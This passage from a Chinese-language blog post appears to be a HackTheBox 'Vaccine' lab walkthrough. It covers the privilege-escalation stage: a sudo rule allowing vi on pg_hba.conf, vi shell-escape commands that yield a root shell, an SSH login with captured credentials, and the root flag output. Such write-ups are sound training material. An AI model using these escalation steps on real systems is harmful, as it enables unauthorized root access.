+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">User postgres may run the following commands on vaccine:</span><br><span class="line">    (ALL) /bin/vi /etc/postgresql/11/main/pg_hba.conf</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>PostgreSQL 的存储和配置路径在Linux中，数据目录：/var/lib/postgresql/&lt;版本号&gt;/main，配置目录：/etc/postgresql/&lt;版本号&gt;/main/</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">vi -c <span class="string">&#x27;:/bin/sh&#x27;</span> /dev/null</span><br><span class="line"></span><br><span class="line"><span class="built_in">sudo</span> /bin/vi /etc/postgresql/11/main/pg_hba.conf -c <span class="string">&#x27;:/bin/sh&#x27;</span> /dev/null</span><br></pre></td></tr></table></figure>
+<p>上述提权命令不行，必须严格按照/bin/vi /etc/postgresql/11/main/pg_hba.conf这个命令执行。</p>
+<p>sqlmap的os shell很不稳定，经常掉线，我们已经拿到了postgres这个用户的用户名密码，直接通过ssh登录即可。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh postgres@10.129.95.174</span><br></pre></td></tr></table></figure>
+<p>提权过程：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> /bin/vi /etc/postgresql/11/main/pg_hba.conf</span><br><span class="line"></span><br><span class="line">:<span class="built_in">set</span> shell=/bin/sh</span><br><span class="line">:shell</span><br><span class="line"></span><br><span class="line"><span class="comment"># id</span></span><br><span class="line">uid=0(root) gid=0(root) <span class="built_in">groups</span>=0(root)</span><br><span class="line"><span class="comment"># ls</span></span><br><span class="line">11  user.txt</span><br><span class="line"><span class="comment"># cd /root</span></span><br><span class="line"><span class="comment"># ls</span></span><br><span class="line">pg_hba.conf  root.txt  snap</span><br><span class="line"><span class="comment"># cat root.txt</span></span><br><span class="line">dd6e058e814260bc70e9bbdef2715849</span><br></pre></td></tr></table></figure>
+<p>拿到用户的凭证后尽量通过ssh登录，这样终端比较稳定，反弹shell很多操作无法执行，指令会输出特殊符号，并且连接随时会断开。</p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/HTB/" rel="tag"># HTB</a>
+              <a href="/tags/Penetration-Testing/" rel="tag"># Penetration Testing</a>
+              <a href="/tags/sql-injection/" rel="tag"># sql-injection</a>
+              <a href="/tags/sqlmap/" rel="tag"># sqlmap</a>
+              <a href="/tags/zip2john/" rel="tag"># zip2john</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/2026/05/17/Hackthebox-StartingPoint-Tier2-Oopsie/" rel="prev" title="Hackthebox-StartingPoint-Tier2-Oopsie">
+                  <i class="fa fa-angle-left"></i> Hackthebox-StartingPoint-Tier2-Oopsie
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/2026/07/12/CISP%E8%80%83%E8%AF%95%E9%A2%98%E7%AE%80%E8%AE%B0/" rel="next" title="CISP考试题简记">
+                  CISP考试题简记 <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">Aono</span>
+  </div>
+<div class="busuanzi-count">
+    <span class="post-meta-item" id="busuanzi_container_site_uv">
+      <span class="post-meta-item-icon">
+        <i class="fa fa-user"></i>
+      </span>
+      <span class="site-uv" title="总访客量">
+        <span id="busuanzi_value_site_uv"></span>
+      </span>
+    </span>
+    <span class="post-meta-item" id="busuanzi_container_site_pv">
+      <span class="post-meta-item-icon">
+        <i class="fa fa-eye"></i>
+      </span>
+      <span class="site-pv" title="总访问量">
+        <span id="busuanzi_value_site_pv"></span>
+      </span>
+    </span>
+</div>
+  <div class="powered-by">由 <a href="https://hexo.io/" rel="noopener" target="_blank">Hexo</a> & <a href="https://theme-next.js.org/" rel="noopener" target="_blank">NexT.Gemini</a> 强力驱动
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+
+</body>
+</html>
